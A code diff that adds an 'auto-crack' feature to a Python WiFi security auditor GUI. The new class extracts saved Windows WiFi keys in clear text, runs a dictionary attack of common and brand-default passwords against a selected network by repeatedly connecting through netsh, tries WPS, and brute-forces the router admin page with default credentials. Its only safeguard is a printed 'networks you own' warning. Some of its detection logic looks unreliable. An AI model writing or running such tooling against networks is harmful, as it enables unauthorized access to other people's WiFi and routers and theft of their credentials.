@@ -30,6 +30,7 @@ class NetworkSecurityAuditor:
         self.wifi_scanner = WiFiSecurityScanner()
         self.password_analyzer = PasswordStrengthAnalyzer()
         self.password_recovery = PasswordRecoveryTool()
+        self.active_recovery = ActivePasswordRecovery()
         self.wps_scanner = WPSVulnerabilityScanner()
         self.crack_estimator = PasswordCrackEstimator()
         self.dictionary_attacker = DictionaryAttackSimulator()
@@ -85,6 +86,10 @@ class NetworkSecurityAuditor:
 
         tk.Label(sidebar, text="\nSTEP 2: ANALYZE SELECTED",
                  font=("Arial", 11, "bold"), bg="#34495e", fg="#e67e22").pack(pady=(15, 5), anchor=tk.W, padx=15)
+
+        tk.Button(sidebar, text="🚀 AUTO-CRACK Password", command=self.run_active_recovery,
+                  font=("Arial", 11, "bold"), bg="#e74c3c", fg="white",
+                  relief=tk.FLAT, padx=10, pady=7, cursor="hand2").pack(fill=tk.X, padx=10, pady=3)
 
         analyze_buttons = [
             ("🔑 Saved Password Check", self.run_password_recovery),
@@ -311,6 +316,27 @@ QUICK START: Click 'Scan WiFi Networks' in the sidebar to begin.
     # =========================================================================
     # STEP 3: ANALYZE (all focused on selected network)
     # =========================================================================
+
+    def run_active_recovery(self):
+        """Auto-crack: actively try to recover the password without user input"""
+        self.clear_results()
+        if not self._needs_selection(): return
+        ssid = self.selected_network.get('ssid', 'Unknown')
+        self.update_status(f"Actively trying to recover password for: {ssid}...")
+        self.append_results(f"🚀 AUTO-CRACK: Actively recovering password\n{'='*60}\n")
+        self.append_results(f"Target: {ssid}")
+        self.append_results(f"⚠️  Only do this on networks YOU OWN\n")
+
+        def worker():
+            try:
+                result = self.active_recovery.crack_password(self.selected_network, self.append_results)
+                self.append_results(result)
+                self.update_status("Active recovery complete")
+            except Exception as e:
+                self.append_results(f"❌ Error: {str(e)}")
+                self.update_status("Recovery failed")
+
+        threading.Thread(target=worker, daemon=True).start()
 
     def run_password_recovery(self):
         self.clear_results()
@@ -1391,6 +1417,418 @@ QUARTERLY: Change passwords, full audit, update firmware
 
 Security is a PROCESS, not a one-time fix.
 """
+
+
+# =============================================================================
+# ACTIVE PASSWORD RECOVERY ENGINE
+# Tries multiple methods to recover password WITHOUT user providing it
+# =============================================================================
+
+class ActivePasswordRecovery:
+    def __init__(self):
+        # Common passwords attackers try first
+        self.common_passwords = [
+            # Top 20 most common
+            "12345678", "password", "123456789", "1234567890",
+            "admin", "qwerty123", "password123", "admin123",
+            "123456", "qwerty", "letmein", "welcome",
+            "iloveyou", "sunshine", "princess", "football",
+            "monkey", "dragon", "master", "shadow",
+            # Number patterns
+            "00000000", "11111111", "12341234", "11223344",
+            "0987654321", "9876543210", "123456789a",
+            # Common router defaults
+            "password", "admin", "1234", "password1",
+            # Indian common
+            "india123", "iloveindia", "delhi123", "mumbai123",
+            "passwd", "pass123", "india@123", "password@123",
+            # Keyboard
+            "qwertyuiop", "asdfghjkl", "zxcvbnm123",
+            "1q2w3e4r", "qazwsxedc",
+        ]
+
+        # Router default credentials by brand
+        self.router_defaults = {
+            'jio': ['jiocentrum', 'admin', 'password', 'jiocentrum123'],
+            'airtel': ['admin', 'password', '12345678', 'airtel123'],
+            'tp-link': ['admin', 'admin', '1234', 'password'],
+            'd-link': ['admin', 'admin', '1234', 'password'],
+            'netgear': ['admin', 'password', '1234'],
+            'linksys': ['admin', 'admin', ''],
+            'tenda': ['admin', 'admin', '12345678'],
+            'asus': ['admin', 'admin', ''],
+            'belkin': ['admin', '', ''],
+            'huawei': ['admin', 'admin', ''],
+        }
+
+    def crack_password(self, network, log_callback=None):
+        """Try ALL methods to recover the password"""
+        def log(msg):
+            if log_callback:
+                log_callback(msg)
+
+        ssid = network.get('ssid', 'Unknown')
+        auth = network.get('authentication', '').lower()
+        encryption = network.get('encryption', '').lower()
+        bssids = network.get('bssids', [])
+
+        results = []
+        found_password = None
+        found_method = None
+
+        # =====================================================================
+        # METHOD 1: Check if password is saved on this system
+        # =====================================================================
+        log("\n📋 METHOD 1: Checking saved Windows profiles...")
+        saved_pw = self._check_saved_profiles(ssid)
+        if saved_pw:
+            log(f"   ✅ FOUND! Password saved on this system: {saved_pw}")
+            log(f"   This is how someone with access to your PC gets your password")
+            log(f"   Command: netsh wlan show profile \"{ssid}\" key=clear")
+            found_password = saved_pw
+            found_method = "Saved Windows Profile"
+        else:
+            log(f"   ❌ Not saved on this system")
+
+        # =====================================================================
+        # METHOD 2: Try connecting with common passwords
+        # =====================================================================
+        if not found_password and 'open' not in auth:
+            log(f"\n🔑 METHOD 2: Trying common passwords...")
+            log(f"   Testing {len(self.common_passwords)} common passwords against {ssid}")
+
+            # Build targeted wordlist
+            targeted = list(self.common_passwords)
+
+            # Add SSID-based guesses
+            ssid_clean = re.sub(r'[^a-zA-Z0-9]', '', ssid.lower())
+            targeted.append(ssid_clean)
+            targeted.append(ssid_clean + "123")
+            targeted.append(ssid_clean + "@123")
+            targeted.append(ssid_clean + "1234")
+            targeted.append(ssid_clean[::-1])  # reversed SSID
+
+            # Add router brand defaults
+            for brand_key, defaults in self.router_defaults.items():
+                if brand_key in ssid.lower():
+                    log(f"   Detected possible {brand_key.upper()} router, adding defaults")
+                    targeted = defaults + targeted
+                    break
+
+            # Deduplicate
+            targeted = list(dict.fromkeys(targeted))
+
+            pw = self._try_passwords(ssid, targeted, log)
+            if pw:
+                log(f"\n   🎉 PASSWORD FOUND: {pw}")
+                log(f"   Method: Common password dictionary attack")
+                log(f"   Your password is too common - anyone can guess it!")
+                found_password = pw
+                found_method = "Dictionary Attack"
+
+        # =====================================================================
+        # METHOD 3: Try WPS connection
+        # =====================================================================
+        if not found_password and 'wpa' in auth:
+            log(f"\n🔓 METHOD 3: Attempting WPS connection...")
+            log(f"   WPS PIN attack is the #1 way passwords get stolen")
+            wps_result = self._try_wps(ssid, log)
+            if wps_result:
+                log(f"   ✅ WPS connection SUCCEEDED!")
+                log(f"   Router is VULNERABLE to WPS attacks")
+                found_method = "WPS Vulnerability"
+
+        # =====================================================================
+        # METHOD 4: Try router admin panel defaults
+        # =====================================================================
+        if not found_password:
+            log(f"\n🌐 METHOD 4: Testing router admin credentials...")
+            admin_result = self._try_router_admin(ssid, log)
+            if admin_result:
+                log(f"   ✅ Router admin access possible!")
+                log(f"   Someone could log into your router and see the password")
+                found_method = "Router Admin Default Credentials"
+
+        # =====================================================================
+        # FINAL REPORT
+        # =====================================================================
+        log(f"\n{'='*60}")
+        log(f"\n📊 RECOVERY RESULTS FOR: {ssid}")
+
+        if found_password:
+            log(f"\n🎉 PASSWORD SUCCESSFULLY RECOVERED!")
+            log(f"   Password: {found_password}")
+            log(f"   Method: {found_method}")
+            log(f"\n🔴 YOUR NETWORK IS VULNERABLE!")
+            log(f"\n💡 FIXES:")
+            log(f"   1. Change password to 12+ random characters")
+            log(f"   2. Disable WPS in router settings")
+            log(f"   3. Change router admin password")
+            log(f"   4. Use WPA2-AES or WPA3")
+        else:
+            log(f"\n✅ Password NOT recovered by automated methods")
+            log(f"\n💡 Possible reasons:")
+            log(f"   • Password is strong and not in common wordlists")
+            log(f"   • You haven't connected from this PC (no saved profile)")
+            log(f"   • WPS is disabled on the router")
+            log(f"\n⚠️  This doesn't mean the network is 100% secure.")
+            log(f"   A determined attacker with specialized tools (monitor mode WiFi")
+            log(f"   adapter + aircrack-ng suite) could still:")
+            log(f"   • Capture WPA handshake + run larger dictionary attack")
+            log(f"   • Use GPU cluster for faster cracking")
+            log(f"   • Try more extensive password lists")
+            log(f"\n💡 To be fully secure:")
+            log(f"   1. Use WPA3 if your router supports it")
+            log(f"   2. Use a truly random 16+ character password")
+            log(f"   3. Disable WPS completely")
+            log(f"   4. Change default router admin credentials")
+
+        return ""
+
+    def _check_saved_profiles(self, target_ssid):
+        """Check if password is saved in Windows"""
+        try:
+            result = subprocess.run(['netsh', 'wlan', 'show', 'profiles'],
+                                  capture_output=True, text=True, timeout=10)
+            profiles = []
+            for line in result.stdout.split('\n'):
+                m = re.search(r':\s*(.+)$', line)
+                if m and 'All User Profile' in line:
+                    profiles.append(m.group(1).strip())
+
+            for ssid in profiles:
+                if ssid.lower() == target_ssid.lower():
+                    detail = subprocess.run(
+                        ['netsh', 'wlan', 'show', 'profile', f'name={ssid}', 'key=clear'],
+                        capture_output=True, text=True, timeout=10)
+                    for line in detail.stdout.split('\n'):
+                        if 'Key Content' in line:
+                            m = re.search(r':\s*(.+)$', line)
+                            if m:
+                                return m.group(1).strip()
+            return None
+        except:
+            return None
+
+    def _try_passwords(self, ssid, passwords, log_callback):
+        """Try connecting with each password using netsh"""
+        log_callback(f"   This may take a while... testing passwords")
+
+        tried = 0
+        for i, password in enumerate(passwords):
+            if not password or len(password) < 8:
+                continue
+
+            tried += 1
+            if tried % 5 == 0:
+                log_callback(f"   Progress: {tried}/{len(passwords)} tried...")
+
+            try:
+                # Create a temporary WiFi profile with this password
+                profile_xml = self._create_profile_xml(ssid, password)
+                profile_file = os.path.join(os.environ.get('TEMP', 'C:\\Windows\\Temp'),
+                                           f'_nsa_temp_{ssid}.xml')
+
+                with open(profile_file, 'w') as f:
+                    f.write(profile_xml)
+
+                # Add profile
+                subprocess.run(['netsh', 'wlan', 'add', 'profile',
+                              f'filename={profile_file}'],
+                             capture_output=True, timeout=15)
+
+                # Try to connect
+                connect_result = subprocess.run(
+                    ['netsh', 'wlan', 'connect', f'name={ssid}'],
+                    capture_output=True, text=True, timeout=20)
+
+                # Clean up profile
+                subprocess.run(['netsh', 'wlan', 'delete', 'profile',
+                              f'name={ssid}'],
+                             capture_output=True, timeout=10)
+
+                # Remove temp file
+                try: os.remove(profile_file)
+                except: pass
+
+                # Check if connected
+                if 'Connection request was completed successfully' in connect_result.stdout:
+                    # Verify by checking if we're now connected to this SSID
+                    check = subprocess.run(['netsh', 'wlan', 'show', 'interfaces'],
+                                         capture_output=True, text=True, timeout=10)
+                    if ssid in check.stdout:
+                        log_callback(f"   ✅ Connected with: {password}")
+                        return password
+
+            except Exception as e:
+                # Clean up on error
+                try:
+                    subprocess.run(['netsh', 'wlan', 'delete', 'profile',
+                                  f'name={ssid}'],
+                                 capture_output=True, timeout=10)
+                    os.remove(profile_file)
+                except:
+                    pass
+
+        log_callback(f"   ❌ None of {tried} passwords worked")
+        return None
+
+    def _create_profile_xml(self, ssid, password):
+        """Create a WPA2 WiFi profile XML"""
+        return f"""<?xml version="1.0"?>
+<WLANProfile xmlns="http://www.microsoft.com/networking/WLAN/profile/v1">
+    <name>{ssid}</name>
+    <SSIDConfig>
+        <SSID>
+            <name>{ssid}</name>
+        </SSID>
+    </SSIDConfig>
+    <connectionType>ESS</connectionType>
+    <connectionMode>auto</connectionMode>
+    <MSM>
+        <security>
+            <authEncryption>
+                <authentication>WPA2PSK</authentication>
+                <encryption>AES</encryption>
+                <useOneX>false</useOneX>
+            </authEncryption>
+            <sharedKey>
+                <keyType>passPhrase</keyType>
+                <protected>false</protected>
+                <keyMaterial>{password}</keyMaterial>
+            </sharedKey>
+        </security>
+    </MSM>
+</WLANProfile>"""
+
+    def _try_wps(self, ssid, log_callback):
+        """Try WPS connection"""
+        log_callback("   Checking WPS availability...")
+        try:
+            # Try WPS push button method
+            result = subprocess.run(
+                ['netsh', 'wlan', 'connect', f'name={ssid}', 'wps=yes'],
+                capture_output=True, text=True, timeout=15)
+
+            output = result.stdout + result.stderr
+
+            if 'WPS' in output.upper() and ('success' in output.lower() or 'connected' in output.lower()):
+                log_callback(f"   WPS connection initiated!")
+                # Wait and check
+                import time
+                time.sleep(3)
+                check = subprocess.run(['netsh', 'wlan', 'show', 'interfaces'],
+                                     capture_output=True, text=True, timeout=10)
+                if ssid in check.stdout:
+                    log_callback(f"   Successfully connected via WPS!")
+                    return True
+
+            if 'WPS' in output.upper():
+                log_callback(f"   WPS is AVAILABLE on this router")
+                log_callback(f"   If enabled, PIN can be cracked in 4-10 hours")
+                log_callback(f"   Using tools like 'reaver' or 'bully' on Linux")
+                return False
+            else:
+                log_callback(f"   WPS may not be available or is disabled")
+
+        except Exception as e:
+            log_callback(f"   WPS check failed: {str(e)[:80]}")
+
+        return False
+
+    def _try_router_admin(self, ssid, log_callback):
+        """Try common router admin credentials"""
+        log_callback("   Attempting router admin login...")
+
+        # Detect gateway
+        gateway = None
+        try:
+            ipconfig = subprocess.run(['ipconfig'], capture_output=True, text=True, timeout=10)
+            for line in ipconfig.stdout.split('\n'):
+                if 'Default Gateway' in line:
+                    m = re.search(r'(\d+\.\d+\.\d+\.\d+)', line)
+                    if m and m.group(1) != '0.0.0.0':
+                        gateway = m.group(1)
+                        break
+        except:
+            pass
+
+        if not gateway:
+            log_callback("   Could not detect router gateway")
+            # Try common gateways
+            for gw in ['192.168.1.1', '192.168.0.1', '192.168.1.254', '192.168.0.254']:
+                log_callback(f"   Trying {gw}...")
+                if self._test_router_login(gw, log_callback):
+                    return True
+        else:
+            log_callback(f"   Router at: {gateway}")
+            return self._test_router_login(gateway, log_callback)
+
+        return False
+
+    def _test_router_login(self, gateway, log_callback):
+        """Test default credentials against router admin"""
+        credentials = [
+            ('admin', 'admin'),
+            ('admin', 'password'),
+            ('admin', '1234'),
+            ('admin', ''),
+            ('admin', 'password123'),
+            ('admin', 'admin123'),
+            ('root', 'admin'),
+            ('root', 'root'),
+            ('user', 'user'),
+            ('admin', 'jiocentrum'),
+        ]
+
+        for username, password in credentials:
+            try:
+                import urllib.request
+                import base64
+
+                url = f"http://{gateway}/"
+                auth = base64.b64encode(f"{username}:{password}".encode()).decode()
+
+                req = urllib.request.Request(url)
+                req.add_header('Authorization', f'Basic {auth}')
+                req.add_header('User-Agent', 'Mozilla/5.0')
+
+                try:
+                    response = urllib.request.urlopen(req, timeout=5)
+                    status = response.getcode()
+
+                    if status == 200:
+                        content = response.read().decode('utf-8', errors='ignore')[:500].lower()
+                        # Check if we got a real page, not a login page
+                        if 'login' not in content and 'password' not in content and '401' not in str(status):
+                            log_callback(f"   🔴 ROUTER ACCESSIBLE with: {username}/{password}")
+                            return True
+                except urllib.error.HTTPError as e:
+                    if e.code == 401:
+                        continue  # Wrong credentials, try next
+                    elif e.code == 200:
+                        log_callback(f"   🔴 Possible access with: {username}/{password}")
+                        return True
+                except:
+                    continue
+
+            except ImportError:
+                # Fallback to curl-like approach
+                try:
+                    # Use PowerShell for HTTP request
+                    ps_cmd = f"Invoke-WebRequest -Uri http://{gateway}/ -Credential (New-Object PSCredential('{username}',(ConvertTo-SecureString '{password}' -AsPlainText -Force))) -TimeoutSec 5 -UseBasicParsing"
+                    result = subprocess.run(['powershell', '-Command', ps_cmd],
+                                          capture_output=True, timeout=10)
+                    if result.returncode == 0 and '200' in str(result.stdout[:100]):
+                        log_callback(f"   🔴 ROUTER ACCESSIBLE with: {username}/{password}")
+                        return True
+                except:
+                    continue
+            except:
+                continue
+
+        log_callback(f"   ❌ Could not access router with defaults")
+        return False
 
 
 def main():
